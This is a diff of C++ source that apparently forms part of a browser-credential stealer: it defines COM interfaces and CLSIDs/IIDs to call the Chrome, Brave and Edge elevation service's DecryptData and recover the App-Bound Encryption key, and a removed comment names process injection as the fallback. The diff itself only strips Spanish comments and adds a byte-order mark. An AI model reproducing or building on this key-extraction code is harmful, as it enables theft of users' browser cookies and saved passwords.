@@ -1,4 +1,4 @@
-#include "appbound.h"
+﻿#include "appbound.h"
 #include "../utils/crypto.h"
 #include <windows.h>
 #include <objbase.h>
@@ -17,8 +17,8 @@ struct IElevator : public IUnknown {
     virtual HRESULT STDMETHODCALLTYPE DecryptData(BSTR, BSTR*, DWORD*) = 0;
 };
 
-// Edge expone DecryptData en el slot 8 del vtable (3 metodos base extra
-// IElevatorEdgeBase antes de los 3 metodos conocidos). Ver xaitax/Chrome-App-Bound-Encryption-Decryption.
+
+
 struct IEdgeBasePlaceholder : public IUnknown {
     virtual HRESULT STDMETHODCALLTYPE EdgeBase1(void) = 0;
     virtual HRESULT STDMETHODCALLTYPE EdgeBase2(void) = 0;
@@ -130,7 +130,7 @@ static bool TryClsidEdge(const std::vector<uint8_t>& blob, const wchar_t* clsidS
 
 static bool TryClsid(const std::vector<uint8_t>& blob, const wchar_t* clsidStr,
                      std::vector<uint8_t>& key, long& hrOut, unsigned long& errOut) {
-    // Wrapper legacy: intenta IElevator2Chrome y luego IElevator clasico.
+
     const wchar_t* kBase = L"{A949CB4E-C4F9-44C4-B213-6BF8AA9AC69C}";
     const wchar_t* kV2 = L"{1BF5208B-295F-4992-B5F4-3A9BB6494838}";
     hrOut = 0;
@@ -146,8 +146,8 @@ std::vector<uint8_t> TryAppBoundKey(const std::string& appDir, bool braveFirst) 
     const wchar_t* chrome = L"{708860E0-F641-4611-8895-7D867DD3675B}";
     const wchar_t* brave = L"{576B31AF-6369-4B6B-8560-E4B203A97A8B}";
     const wchar_t* edge = L"{1FCBE96C-1697-43AF-9140-2897C7C69767}";
-    // IIDs: DecryptData conserva offset entre IElevator e IElevator2, asi que
-    // basta con pedir la IID nueva con el mismo vtable para Chrome/Brave.
+
+
     const wchar_t* kBase = L"{A949CB4E-C4F9-44C4-B213-6BF8AA9AC69C}";
     const wchar_t* kChrome = L"{463ABECF-410D-407F-8AF5-0DF35A005CC8}";
     const wchar_t* kChromeV2 = L"{1BF5208B-295F-4992-B5F4-3A9BB6494838}";
@@ -155,9 +155,9 @@ std::vector<uint8_t> TryAppBoundKey(const std::string& appDir, bool braveFirst) 
     const wchar_t* kEdgeV2 = L"{8F7B6792-784D-4047-845D-1782EFBEF205}";
     long hr = 0;
     unsigned long er = 0;
-    // Edge primero con su propio vtable (slot 8). Si el llamante no esta en el
-    // directorio de Edge esto falla por validacion de ruta: es esperado fuera
-    // del proceso del navegador, el fallback real es la inyeccion (inject.cpp).
+
+
+
     if (TryClsidEdge(blob, edge, kEdgeV2, key)) return key;
     if (TryClsidEdge(blob, edge, kEdge, key)) return key;
     if (braveFirst) {
